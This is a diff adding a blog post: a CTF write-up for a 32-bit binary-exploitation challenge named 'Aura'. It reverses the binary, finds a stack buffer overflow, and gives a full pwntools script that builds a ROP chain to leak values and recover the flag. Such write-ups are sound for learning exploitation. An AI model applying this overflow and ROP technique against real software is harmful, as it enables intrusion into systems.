@@ -1,0 +1,105 @@
+---
+title: 'Aura - 32-bit ROP Challenge'
+date: '2025-10-25'
+lastmod: '2025-10-25'
+tags: ['pwn', 'binary exploitation', 'ctf', 'ROP', '32-bit']
+draft: false
+images: []
+summary: 'A 32-bit ret2win-style pwn where a buffer overflow is turned into an ROP chain that calls every leaf function to recover the magic "aura" value and read the flag.'
+authors: ['default']
+---
+
+## Overview
+
+In this challenge we were provided with an `aura.tar` file having a binary named `aura` and docker files for testing locally.
+
+![file info](/static/images/aura-1.png)
+
+The `aura` binary is a non-stripped 32-bit ELF, so let's open it up in Ghidra.
+
+## Reversing
+
+After a bit of wandering I found 2 functions that seemed interesting.
+
+The `init_` function initializes the values for the global variables `a`–`g`, and `aura` — the sum of the 7 variables.
+
+![init function](/static/images/aura-2.png)
+
+And the `menu` function, which has our sweet buffer overflow.
+
+![menu overflow](/static/images/aura-3.png)
+
+So our initial plan might be to just overflow the buffer and put the address of the line after the second check for the `aura` value — but our flow will break, since the `fd` that should contain the value for the `open("flag.txt")` call will be empty.
+
+So after looking at each function `A`–`G` further: when called, each one prints the value of its respective variable.
+
+![A-G leak functions](/static/images/aura-4.png)
+
+## Exploitation
+
+So we can construct an ROP chain that calls every function from `A` through `G`, and then calculate the total aura to get the flag.
+
+```python
+from pwn import *
+import ctypes
+context.log_level = 'debug'
+
+elf = ELF('./aura')
+# io = process('./aura')
+
+if sys.argc < 2:
+    print("format")
+    exit(0)
+ip = sys.argv[1]
+port = int(sys.argv[2])
+io = remote(ip, port)
+
+# Addresses of functions A-G
+A = elf.symbols['A']
+B = elf.symbols['B']
+C = elf.symbols['C']
+D = elf.symbols['D']
+E = elf.symbols['E']
+F = elf.symbols['F']
+G = elf.symbols['G']
+FUNC_START = elf.symbols['menu']
+
+OFFSET = 128
+
+# Build ROP chain
+payload = b'A' * OFFSET
+payload += p32(A)
+payload += p32(B)
+payload += p32(C)
+payload += p32(D)
+payload += p32(E)
+payload += p32(F)
+payload += p32(G)
+payload += p32(FUNC_START)
+
+io.sendlineafter(b'>> ', b'0')
+io.sendlineafter(b'got : ', payload)
+
+io.recv()
+output = io.recv().decode()
+io.sendline(b'0')
+print("Aura-points : ")
+import re
+numbers = list(map(int, re.findall(r'Aura = \+(\d+)', output)))
+print(f'==========={numbers}===========')
+
+# converting the calculated integer to 32-bit integer
+total_exp = sum(numbers)
+total_exp = total_exp & 0xffffffff
+total_exp = ctypes.c_int32(total_exp).value
+print("Total Aura : ", total_exp)
+
+io.sendafter(b'got : ', str(total_exp).encode())
+print("The received flag is : ", io.recv().decode())
+```
+
+So what we did is: calculated the offset of the buffer from the return address, which is **128**, then put the address of each function on the stack, finally calling the `menu` function again, and submitting the right sum gets us the flag. :-)
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / aura](https://github.com/HammadAhmedCheema/pwn/tree/main/aura)
